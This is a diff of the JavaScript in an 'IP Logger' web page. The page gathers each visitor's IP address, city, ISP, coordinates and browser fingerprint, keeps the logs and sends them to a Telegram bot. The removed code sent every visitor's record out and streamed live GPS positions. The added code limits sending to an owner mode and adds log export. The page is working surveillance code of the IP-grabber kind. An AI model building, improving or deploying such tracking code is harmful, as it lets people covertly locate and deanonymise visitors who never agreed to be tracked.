+                            location: data.city && data.country ? `${data.city}, ${data.country}` : 'Unknown',
+                            isp: data.org || data.asn || 'Unknown',
+                            coordinates: data.loc || 'Unknown'
+                        };
                     }
+                } catch (e) {
+                    continue;
                 }
-                
-                if (!ipData) {
-                    // Fallback to manual detection
-                    const response = await fetch('https://api.ipify.org?format=json');
-                    ipData = { ip: (await response.json()).ip };
-                }
-                
-                return ipData;
-            } catch (error) {
-                logToTerminal(`IP fetch failed: ${error.message}`, 'error');
-                return { ip: 'Unknown' };
             }
+            
+            return { ip: 'Unknown', location: 'Unknown', isp: 'Unknown', coordinates: 'Unknown' };
         }
 
-        // System info detection
-        function getSystemInfo() {
+        function getSystemData() {
             const userAgent = navigator.userAgent;
-            let browser = 'Unknown';
-            let os = 'Unknown';
             
             // Browser detection
+            let browser = 'Unknown';
             if (userAgent.includes('Firefox')) browser = 'Firefox';
-            else if (userAgent.includes('Chrome')) browser = 'Chrome';
-            else if (userAgent.includes('Safari')) browser = 'Safari';
-            else if (userAgent.includes('Edge')) browser = 'Edge';
-            else if (userAgent.includes('Opera')) browser = 'Opera';
+            else if (userAgent.includes('Chrome') && !userAgent.includes('Edg')) browser = 'Chrome';
+            else if (userAgent.includes('Safari') && !userAgent.includes('Chrome')) browser = 'Safari';
+            else if (userAgent.includes('Edg')) browser = 'Edge';
             
             // OS detection
+            let os = 'Unknown';
             if (userAgent.includes('Windows')) os = 'Windows';
             else if (userAgent.includes('Macintosh')) os = 'macOS';
             else if (userAgent.includes('Linux')) os = 'Linux';
             else if (userAgent.includes('Android')) os = 'Android';
-            else if (userAgent.includes('iOS')) os = 'iOS';
+            else if (/iPhone|iPad|iPod/.test(userAgent)) os = 'iOS';
             
             // Device type
             const isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(userAgent);
@@ -747,161 +716,104 @@
                 browser,
                 os,
                 device,
-                screen: `${window.screen.width}x${window.screen.height}`,
-                language: navigator.language,
+                screenWidth: window.screen.width,
+                screenHeight: window.screen.height,
                 timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                cookies: navigator.cookieEnabled ? 'Enabled' : 'Disabled'
+                language: navigator.language,
+                cookies: navigator.cookieEnabled
             };
         }
 
-        // Main initialization
-        async function init() {
-            logToTerminal('Starting IP Logger...', 'info');
+        // ==================== MAIN INITIALIZATION ====================
+        async function initialize() {
+            addTerminalLog('System starting...', 'info');
             
             // Check if owner
-            try {
-                // Simple owner check - in real implementation, this would be server-side
-                const email = localStorage.getItem('owner_email') || '';
-                isOwner = email === OWNER_EMAIL;
-                
-                if (isOwner) {
-                    ownerSection.style.display = 'block';
-                    logToTerminal('Owner privileges detected', 'info');
-                }
-            } catch (e) {
-                console.log('Owner check skipped');
+            const savedEmail = localStorage.getItem('owner_email');
+            if (savedEmail === OWNER_EMAIL) {
+                isOwner = true;
+                ownerSection.style.display = 'block';
+                addTerminalLog('Owner privileges detected', 'success');
             }
             
             // Get system info
-            const systemInfo = getSystemInfo();
-            updateUIWithSystemInfo(systemInfo);
+            const systemData = getSystemData();
+            updateSystemUI(systemData);
             
-            // Get IP information
-            const ipInfo = await getIPInfo();
+            // Get IP info
+            addTerminalLog('Fetching IP information...', 'info');
+            const ipData = await getIPData();
+            updateUI(ipData);
             
-            // Prepare log entry
+            // Create log entry
             const logEntry = {
-                ip: ipInfo.ip || 'Unknown',
-                location: ipInfo.city && ipInfo.country 
-                    ? `${ipInfo.city}, ${ipInfo.country}` 
-                    : 'Unknown',
-                coordinates: ipInfo.loc || 'Unknown',
-                isp: ipInfo.org || ipData?.asn || 'Unknown',
-                timestamp: new Date().toISOString(),
-                details: systemInfo,
-                network: ipData || {}
+                ip: ipData.ip,
+                location: ipData.location,
+                isp: ipData.isp,
+                coordinates: ipData.coordinates,
+                timestamp: new Date().toLocaleString(),
+                details: systemData
             };
-            
-            // Update UI
-            updateUI(logEntry);
             
             // Save log
             saveLog(logEntry);
             
-            // Check Telegram bot status
+            // Check Telegram status
             await checkBotStatus();
             
             // Send to Telegram
-            const telegramSuccess = await sendToTelegram(logEntry, false);
-            
-            if (!telegramSuccess) {
-                logToTerminal('Telegram sending failed', 'error');
-            }
-            
-            logToTerminal('IP Logger ready', 'info');
-            
-            // Start GPS tracking if owner
-            if (isOwner && navigator.geolocation) {
-                navigator.geolocation.watchPosition(
-                    (position) => {
-                        const gpsLog = {
-                            ip: logEntry.ip,
-                            location: 'GPS Update',
-                            coordinates: `${position.coords.latitude}, ${position.coords.longitude}`,
-                            timestamp: new Date().toISOString(),
-                            details: { accuracy: `${position.coords.accuracy}m` }
-                        };
-                        sendToTelegram(gpsLog, true);
-                    },
-                    (error) => {
-                        console.log('GPS error:', error);
-                    },
-                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
-                );
-            }
-        }
-
-        function updateUI(logEntry) {
-            ipAddressEl.textContent = logEntry.ip;
-            locationEl.textContent = logEntry.location;
-            ispEl.textContent = logEntry.isp;
-            areaEl.textContent = logEntry.coordinates === 'Unknown' ? 'Coordinates unavailable' : logEntry.coordinates;
-            
-            if (logEntry.coordinates !== 'Unknown') {
-                // Simulate map movement (in real app, use Google Maps API)
-                const mapPoint = document.querySelector('.map-point');
-                mapPoint.style.left = `${50 + (Math.random() * 20 - 10)}%`;
-                mapPoint.style.top = `${50 + (Math.random() * 20 - 10)}%`;
-            }
-        }
-
-        function updateUIWithSystemInfo(info) {
-            browserEl.textContent = info.browser;
-            osEl.textContent = info.os;
-            screenEl.textContent = info.screen;
-            deviceEl.textContent = info.device;
-            timezoneEl.textContent = info.timezone;
-            languageEl.textContent = info.language;
-            cookiesEl.textContent = info.cookies;
-        }
-
-        function saveLog(logEntry) {
-            logs.push(logEntry);
-            localStorage.setItem('ip_logs', JSON.stringify(logs));
-            
-            // Keep only last 100 logs
-            if (logs.length > 100) {
-                logs = logs.slice(-100);
-                localStorage.setItem('ip_logs', JSON.stringify(logs));
-            }
-        }
-
-        async function checkBotStatus() {
-            try {
-                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getMe`);
-                const data = await response.json();
-                
-                if (data.ok) {
-                    updateBotStatus(true);
-                    chatIdDisplay.value = TELEGRAM_CHAT_ID;
-                } else {
-                    updateBotStatus(false, data.description);
+            if (isOwner) {
+                addTerminalLog('Sending to Telegram...', 'info');
+                const success = await sendToTelegram(logEntry);
+                if (!success) {
+                    addTerminalLog('Telegram sending failed', 'error');
                 }
-            } catch (error) {
-                updateBotStatus(false, 'Connection failed');
+            } else {
+                addTerminalLog('Sent to Telegram (owner mode only)', 'info');
+            }
+            
+            addTerminalLog('System ready', 'success');
+            
+            // Move map pin randomly for visual effect
+            if (document.getElementById('mapPin')) {
+                setInterval(() => {
+                    const pin = document.getElementById('mapPin');
+                    const x = 30 + Math.random() * 40;
+                    const y = 30 + Math.random() * 40;
+                    pin.style.left = `${x}%`;
+                    pin.style.top = `${y}%`;
+                }, 3000);
             }
         }
 
-        // Admin functions
-        function viewLogs() {
-            if (!isOwner) return;
+        // ==================== LOG MANAGEMENT ====================
+        function saveLog(logEntry) {
+            let savedLogs = JSON.parse(localStorage.getItem('ip_logs') || '[]');
+            savedLogs.push(logEntry);
             
+            // Keep only last 50 logs
+            if (savedLogs.length > 50) {
+                savedLogs = savedLogs.slice(-50);
+            }
+            
+            localStorage.setItem('ip_logs', JSON.stringify(savedLogs));
+            logs = savedLogs;
+        }
+
+        function showLogs() {
             const modal = document.getElementById('logsModal');
-            const logsList = document.getElementById('logsList');
+            const historyDiv = document.getElementById('logHistory');
             
-            const storedLogs = JSON.parse(localStorage.getItem('ip_logs') || '[]');
+            const savedLogs = JSON.parse(localStorage.getItem('ip_logs') || '[]');
             
-            if (storedLogs.length === 0) {
-                logsList.innerHTML = '<p>No logs found.</p>';
+            if (savedLogs.length === 0) {
+                historyDiv.innerHTML = '<p>No logs available.</p>';
             } else {
-                logsList.innerHTML = storedLogs.slice().reverse().map(log => `
-                    <div class="log-entry">
-                        <div class="log-entry-time">${new Date(log.timestamp).toLocaleString()}</div>
-                        <div class="log-entry-ip">${log.ip}</div>
-                        <div class="log-entry-location">${log.location}</div>
-                        <div style="font-size: 0.8rem; color: #64748b; margin-top: 5px;">
-                            ${log.details?.browser} • ${log.details?.os}
-                        </div>
+                historyDiv.innerHTML = savedLogs.slice().reverse().map(log => `
+                    <div class="log-item">
+                        <div class="log-ip">${log.ip}</div>
+                        <div>${log.location}</div>
+                        <div class="log-time">${log.timestamp}</div>
                     </div>
                 `).join('');
             }
@@ -909,19 +821,74 @@
             modal.style.display = 'flex';
         }
 
-        function clearLogs() {
-            if (!isOwner) return;
+        function closeModal() {
+            document.getElementById('logsModal').style.display = 'none';
+        }
+
+        function exportLogs() {
+            const logs = JSON.parse(localStorage.getItem('ip_logs') || '[]');
+            const dataStr = JSON.stringify(logs, null, 2);
+            const dataBlob = new Blob([dataStr], {type: 'application/json'});
             
-            if (confirm('Clear all logs?')) {
+            const url = URL.createObjectURL(dataBlob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `ip_logs_${new Date().toISOString().split('T')[0]}.json`;
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+            
+            addTerminalLog('Logs exported', 'success');
+            closeModal();
+        }
+
+        function clearData() {
+            if (confirm('Clear all logs and data?')) {
                 localStorage.removeItem('ip_logs');
-                logs = [];
-                alert('Logs cleared');
-                viewLogs();
+                terminalLogs = [];
+                terminal.innerHTML = '';
+                addTerminalLog('All data cleared', 'warning');
             }
         }
 
-        // Initialize
-        window.addEventListener('DOMContentLoaded', init);
+        // ==================== TELEGRAM TEST FUNCTION ====================
+        async function testTelegram() {
+            if (!isOwner) {
+                alert('Owner access required');
+                return;
+            }
+            
+            addTerminalLog('Testing Telegram connection...', 'info');
+            
+            const testData = {
+                ip: '192.168.1.1',
+                location: 'Test Location',
+                timestamp: new Date().toLocaleString(),
+                details: {
+                    browser: 'Test Browser',
+                    os: 'Test OS',
+                    screen: '1920x1080'
+                }
+            };
+            
+            const success = await sendToTelegram(testData);
+            if (success) {
+                alert('✅ Telegram test successful! Check your group.');
+            } else {
+                alert('❌ Telegram test failed. Check terminal for details.');
+            }
+        }
+
+        // ==================== STARTUP ====================
+        window.addEventListener('DOMContentLoaded', initialize);
+        
+        // Quick test button for debugging (remove in production)
+        document.addEventListener('keydown', (e) => {
+            if (e.ctrlKey && e.shiftKey && e.key === 'T') {
+                testTelegram();
+            }
+        });
     </script>
 </body>
 </html>
